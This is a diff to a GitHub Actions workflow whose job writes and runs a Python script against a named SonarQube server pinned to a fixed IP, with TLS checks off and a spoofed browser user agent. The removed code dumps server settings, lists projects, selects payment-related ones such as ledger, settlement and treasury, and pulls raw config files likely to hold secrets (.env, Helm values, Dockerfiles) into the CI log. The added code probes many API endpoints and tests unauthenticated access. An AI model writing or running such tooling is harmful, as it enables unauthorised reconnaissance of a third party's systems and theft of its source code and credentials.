@@ -7,115 +7,43 @@ permissions:
 jobs:
   s:
     runs-on: ubuntu-latest
-    timeout-minutes: 15
+    timeout-minutes: 10
     steps:
       - name: s
         run: |
           cat > /tmp/s.py <<'XEOF'
 
-          import subprocess, json, urllib.parse, time, sys, re
+          import subprocess, json, time
           UA="Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
-          IP="3.212.0.93"
-          HOST="sonarqube.circle.com"
-          def req(path, timeout=30):
+          IP="3.212.0.93"; HOST="sonarqube.circle.com"
+          def req(path, timeout=25, hdr=None):
               a=["curl","-k","-sS","-m",str(timeout),"-A",UA,"--resolve",HOST+":443:"+IP,
-                 "-w","\n__C__%{http_code}|%{size_download}|%{content_type}","https://"+HOST+path]
+                 "-w","\n__C__%{http_code}|%{size_download}","https://"+HOST+path]
+              if hdr:
+                  for h in hdr: a[1:1]=["-H",h]
               p=subprocess.run(a,capture_output=True)
               o=p.stdout.decode('utf8','replace')
-              if "__C__" not in o:
-                  return 0,'','ERR '+p.stderr.decode('utf8','replace')[:120]
-              body,tail=o.rsplit("\n__C__",1)
-              try: code=int(tail.split("|")[0])
-              except Exception: code=0
-              time.sleep(0.5)
-              return code,body,tail
-          def jget(path):
-              c,b,t=req(path)
-              try: return c,json.loads(b),b,t
-              except Exception: return c,None,b,t
-
-          print("== HTTPS SANITY ==",flush=True)
-          c,b,t=req("/api/server/version"); print("VERSION",c,t,repr(b[:60]),flush=True)
-          c,v,_,t=jget("/api/authentication/validate"); print("VALIDATE",c,t,json.dumps(v)[:300] if v is not None else repr(b[:200]),flush=True)
-
-          print("== SETTINGS ==",flush=True)
-          c,sv,raw,t=jget("/api/settings/values")
-          print("SETTINGS",c,t,"keys",len(sv.get("settings",[])) if isinstance(sv,dict) else 0,flush=True)
-          if isinstance(sv,dict):
-              for s in sv.get("settings",[])[:500]:
-                  if not isinstance(s,dict): continue
-                  print("SET\t%s\t%s"%(s.get("key"),str(s.get("value"))[:180].replace("\n"," ")),flush=True)
-          else:
-              print("SETTINGS_RAW",raw[:800],flush=True)
-
-          print("== PROJECTS ==",flush=True)
-          projs=[]
-          for path in ["/api/projects/search?ps=100"]:
-              c,pj,raw,t=jget(path)
-              print("PROJSEARCH",c,t,flush=True)
-              if isinstance(pj,dict) and pj.get("components"):
-                  projs=pj.get("components",[]); total=pj.get("paging",{}).get("total")
-                  print("TOTAL",total,flush=True)
-                  if total and total>100:
-                      c2,pj2,_,_=jget("/api/projects/search?ps=100&p=2")
-                      if isinstance(pj2,dict) and pj2.get("components"):
-                          projs+=pj2.get("components",[])
-              else:
-                  print("PROJRAW",raw[:400],flush=True)
-                  c,pj,raw,t=jget("/api/components/search?qualifiers=TRK&ps=100")
-                  print("COMPSEARCH",c,t,flush=True)
-                  if isinstance(pj,dict): projs=pj.get("components",[])
-          for p in projs:
-              if isinstance(p,dict): print("PRJ\t%s\t%s"%(p.get("key"),p.get("name")),flush=True)
-
-          print("== PICK PROJECTS ==",flush=True)
-          pat=re.compile(r"gateway|ledger|signer|settlement|attester|transfer|payout|treasury",re.I)
-          cands=[p for p in projs if isinstance(p,dict) and pat.search((p.get("key") or "")+" "+(p.get("name") or ""))]
-          sel=cands[:3] if cands else projs[:3]
-          print("CANDS",len(cands),"SEL",[p.get("key") for p in sel],flush=True)
-
-          files=[]
-          for p in sel:
-              k=p.get("key")
-              c,tj,raw,t=jget("/api/components/tree?component=%s&qualifiers=FIL&ps=500&s=path"%urllib.parse.quote(k,safe=""))
-              if not (isinstance(tj,dict) and tj.get("components")):
-                  print("TREE1_FAIL",k,c,raw[:200] if isinstance(raw,str) else "",flush=True)
-                  c,tj,raw,t=jget("/api/components/tree?key=%s&qualifiers=FIL&ps=500&s=path"%urllib.parse.quote(k,safe=""))
-              comps=tj.get("components",[]) if isinstance(tj,dict) else []
-              print("TREE\t%s\t%s\t%d"%(k,c,len(comps)),flush=True)
-              for cm in comps:
-                  if not isinstance(cm,dict): continue
-                  path=cm.get("path") or cm.get("name") or ""
-                  files.append((k,path))
-
-          print("FILES_TOTAL",len(files),flush=True)
-
-          pref=re.compile(r"(values.*\.ya?ml|\.ya?ml$|\.yml$|\.env|Dockerfile|docker-compose|\.tf$|\.json$|\.toml$)",re.I)
-          depf=re.compile(r"helm|deploy|k8s|chart|config|env|docker|values|infra|ops|manifest",re.I)
-          score=lambda k,p: (2 if pref.search(p.split("/")[-1]) else 0) + (2 if depf.search(p) else 0) + (1 if p.count("/")<=2 else 0)
-          ranked=sorted(files,key=lambda x:-score(*x))
-          picked=[]; seen=set()
-          for k,p in ranked:
-              if (k,p) in seen: continue
-              seen.add((k,p)); picked.append((k,p))
-              if len(picked)>=12: break
-          print("PICKED",flush=True)
-          for k,p in picked: print("PICK\t%s\t%s"%(k,p),flush=True)
-
-          print("== RAW SOURCES ==",flush=True)
-          n=0
-          for k,p in picked:
-              key=k+":"+p
-              c,b,t=req("/api/sources/raw?key="+urllib.parse.quote(key,safe=""))
-              n+=1
-              print("RAW\t%d\t%s\t%s\t%s\tlen=%d"%(n,c,t,k+":"+p,len(b)),flush=True)
-              if c==200 and b:
-                  lim = 30000
-                  seg = b[:lim]
-                  for line in seg.split("\n"):
-                      print("F\t"+line,flush=True)
-                  if len(b)>lim: print("F\t...[truncated %d bytes]"%(len(b)-lim),flush=True)
-          print("REQCOUNT",n+5,flush=True)
+              if "__C__" not in o: return 0,'','ERR '+p.stderr.decode('utf8','replace')[:100]
+              body,tail=o.rsplit("\n__C__",1); time.sleep(0.4)
+              return int(tail.split("|")[0]), body, tail
+          paths=["/api/system/status","/api/editions/status","/api/navigation/global","/api/languages/list",
+                 "/api/features/list","/api/plugins/installed","/api/metrics/search?ps=5",
+                 "/api/components/search?qualifiers=TRK&ps=5","/api/system/health","/api/ce/activity_status",
+                 "/api/server/version","/api/authentication/validate"]
+          for p in paths:
+              c,b,t=req(p)
+              print("E\t%s\t%s\t%s"%(p,t,b[:400].replace("\n"," ")),flush=True)
+          # html
+          c,b,t=req("/")
+          import re
+          title=re.search(r"<title>(.*?)</title>",b,re.S)
+          print("HTML\t%s\t%s\t%s"%(t,(title.group(1).strip() if title else ""),len(b)),flush=True)
+          for pat in ["window.__","sonar.","sonarqube"]:
+              for line in b.split("\n"):
+                  if pat in line and len(line)<400: print("HTMLHIT\t"+line.strip()[:300],flush=True)
+          # facebook/suggestions are useless; try unauth basic with empty
+          c,b,t=req("/api/projects/search?ps=1")
+          print("PROJ_NOAUTH\t%s\t%s"%(t,b[:200]),flush=True)
           print("DONE",flush=True)
           XEOF
           python3 -u /tmp/s.py
